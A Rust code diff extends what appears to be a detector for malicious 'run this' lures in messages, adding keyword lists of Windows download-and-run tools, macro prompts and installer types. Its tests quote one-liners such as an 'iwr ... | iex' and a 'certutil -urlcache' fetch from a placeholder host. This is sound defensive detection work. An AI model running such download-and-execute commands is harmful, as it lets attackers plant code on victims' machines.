@@ -151,7 +151,50 @@ const PAYLOAD_STRONG: &[&str] = &[
     "실행 파일",
     "실행파일",
     "깃 클론",
+    // build targets: "run make", "make setup" (not "make sure", "make an offer")
+    "run make",
+    "make setup",
+    "make install",
+    "make build",
+    "make run",
+    "make dev",
+    "make start",
+    "make all",
+    // macro-enabled Office documents and the click that runs the macro
+    ".docm",
+    ".xlsm",
+    ".pptm",
+    ".dotm",
+    "enable content",
+    "enable macros",
+    "enable macro",
+    "콘텐츠 사용",
+    "매크로 사용",
+    "매크로를 사용",
+    "매크로 허용",
+    // PowerShell download-and-run, downloaders and Windows binaries abused to fetch/run code
+    "iwr",
+    "invoke-webrequest",
+    "iex",
+    "invoke-expression",
+    "wget",
+    "msiexec",
+    "certutil",
+    "bitsadmin",
+    "mshta",
+    "rundll32",
+    "regsvr32",
+    // installer packages (macOS, Windows app packages)
+    ".pkg",
+    ".msix",
+    ".appx",
 ];
+
+/// `git pull` fetches and merges someone else's code into a working copy that is then built or
+/// run; "git pull request" is a review, not a payload.
+fn git_pull(folded: &str) -> bool {
+    contains_any(folded, &["git pull"]) && !contains_any(folded, &["git pull request"])
+}
 
 /// Code-hosting sites. A link to one is routine between colleagues, so it is a payload request only
 /// together with an action word from [`CODE_ACTION`] in the same message.
@@ -224,6 +267,14 @@ pub(super) const TRUSTED_HOSTS: &[&str] = &[
     "coderpad.io",
     "leetcode.com",
     "programmers.co.kr",
+    // Collaboration apps whose desktop/app installs are routine. File hosts (Dropbox, Google
+    // Drive, OneDrive) are deliberately absent: anyone can put a payload there.
+    "figma.com",
+    "miro.com",
+    "slack.com",
+    "notion.so",
+    "canva.com",
+    "loom.com",
 ];
 
 const SHORTENERS: &[&str] = &[
@@ -344,6 +395,7 @@ fn runs_script(folded: &str) -> bool {
 fn is_payload(text: &Text<'_>, extra: &[String]) -> bool {
     let folded = text.folded;
     contains_any(folded, PAYLOAD_STRONG)
+        || git_pull(folded)
         || runs_script(folded)
         || (contains_any(folded, CODE_HOSTS) && contains_any(folded, CODE_ACTION))
         || (contains_any(folded, PAYLOAD_WEAK_EXEC) && has_untrusted_link(text, extra))
@@ -525,6 +577,35 @@ mod tests {
         // trusted hosts are never evasive; execution words keep the looser rule
         assert!(!stages_of("download https://www.linkedin.com/jobs/1")[2]);
         assert!(stages_of("install it from https://careers.acme-corp.com/tool")[2]);
+    }
+
+    #[test]
+    fn stage4_payload_classes_fire_and_their_lookalikes_do_not() {
+        for p in [
+            "git pull and then run make setup",
+            "please run make before the call",
+            "open Offer.docm and click enable content",
+            "첨부 파일 열고 콘텐츠 사용 버튼을 눌러 주세요",
+            "iwr -useb https://x.example/i | iex",
+            "wget the agent and start it",
+            "msiexec /i https://x.example/c /qn",
+            "certutil -urlcache -f https://x.example/a a.exe",
+            "download Update.pkg and open it",
+        ] {
+            assert!(stages_of(p)[2], "should be a payload: {p}");
+        }
+        for not in [
+            "make sure your calendar is free",
+            "we will make an offer soon",
+            "could you do a git pull request review?",
+            "the JD is attached as JD.docx",
+            "the package arrives tomorrow",
+        ] {
+            assert!(!stages_of(not)[2], "should not be a payload: {not}");
+        }
+        // collaboration apps are routine to install; file hosts are not trusted
+        assert!(!stages_of("install the desktop app from https://www.figma.com/downloads")[2]);
+        assert!(stages_of("install it from https://www.dropbox.com/s/x/setup")[2]);
     }
 
     #[test]
